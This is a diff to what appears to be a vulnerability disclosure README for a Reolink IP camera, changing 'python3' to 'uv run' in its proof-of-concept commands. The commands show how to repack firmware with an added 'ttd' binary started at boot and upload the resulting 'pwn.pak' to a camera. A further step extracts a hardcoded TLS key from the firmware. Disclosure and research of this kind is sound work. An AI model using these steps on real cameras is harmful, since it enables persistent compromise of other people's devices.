@@ -17,15 +17,15 @@ The `app` section is a UBI image holding a gzip squashfs. Only ~31 KB of headroo
 
 ```bash
 # extract the stock pak and app image
-python3 poc/1-unsigned-firmware/pak.py extract stock.pak out/
+uv run poc/1-unsigned-firmware/pak.py extract stock.pak out/
 # modify the app tree: add ttd + "/mnt/app/ttd &" in vg_boot.sh, bump version.json/version_file
 mksquashfs app/ app-new.squashfs -comp gzip -b 16384 -all-root -noappend
 truncate -s <Filesystem size> app-new.squashfs
 printf '[app]\nmode=ubi\nimage=%s/app-new.squashfs\nvol_id=0\nvol_type=dynamic\nvol_name=app\n' "$PWD" > app.ini
 ubinize -o app-new.ubi -m 2048 -p 131072 app.ini
 
-python3 poc/1-unsigned-firmware/pak.py build stock.pak app-new.ubi pwn.pak
-python3 poc/1-unsigned-firmware/pwn_upload.py <camera-ip> <admin-password> pwn.pak \
+uv run poc/1-unsigned-firmware/pak.py build stock.pak app-new.ubi pwn.pak
+uv run poc/1-unsigned-firmware/pwn_upload.py <camera-ip> <admin-password> pwn.pak \
   "IPC_NT1NA45MP.4419_8888888888.E1-Pro.5MP.WIFI18.PT.REOLINK.pak"
 
 sleep 60
@@ -43,7 +43,7 @@ Same class as CVE-2022-21199 (an older 2016 key). That fix moved the key out of 
 Download any firmware image from Reolink's download center and point the script at it:
 
 ```bash
-python3 poc/2-hardcoded-tls-key/keycheck.py firmware.zip
+uv run poc/2-hardcoded-tls-key/keycheck.py firmware.zip
 # 0206283fd94ad3e524faa22252522433  self.key
 # 1c894c5bbcdbed405867f50e1f559d36  self.crt
 ```
